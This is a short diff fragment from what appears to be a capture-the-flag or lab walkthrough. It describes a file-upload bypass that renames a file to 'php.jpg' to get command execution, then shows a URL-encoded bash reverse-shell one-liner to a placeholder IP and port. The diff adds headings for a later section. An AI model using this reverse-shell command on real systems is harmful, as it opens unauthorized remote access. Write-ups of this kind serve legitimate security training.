@@ -74,3 +74,7 @@ File name changed to `php.jpg` and command was executed successful and shows `id
 <img width="466" height="206" alt="image" src="https://github.com/user-attachments/assets/6b71f36e-e5ea-449a-b404-0e38829ffde2" />
 
 To get a shell, command `bash -c 'bash -i >%26 /dev/tcp/IP_ADDR/PORT 0>%261` was executed and it was successfully onbtained shell.
+
+---
+# Shell as theseus
+## Enumeration
